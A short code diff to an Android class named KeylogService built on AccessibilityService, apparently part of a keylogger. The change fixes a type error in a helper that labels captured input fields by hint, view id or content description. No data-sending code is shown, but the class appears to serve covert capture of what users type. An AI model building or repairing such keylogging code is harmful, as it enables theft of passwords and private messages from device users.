@@ -154,8 +154,12 @@ public class KeylogService extends AccessibilityService {
         try {
             CharSequence h = n.getHintText();
             if (h != null) return h.toString();
-            CharSequence id = n.getViewIdResourceName();
-            if (id != null) return id.substring(id.lastIndexOf('/') + 1);
+            CharSequence idC = n.getViewIdResourceName();
+            if (idC != null) {
+                String id = idC.toString();
+                int barra = id.lastIndexOf('/');
+                return (barra >= 0) ? id.substring(barra + 1) : id;
+            }
             CharSequence d = n.getContentDescription();
             if (d != null) return d.toString();
         } catch (Exception ignored) {}
@@ -171,4 +175,4 @@ public class KeylogService extends AccessibilityService {
     }
 
     @Override public void onInterrupt() { }
-            }
+                    }
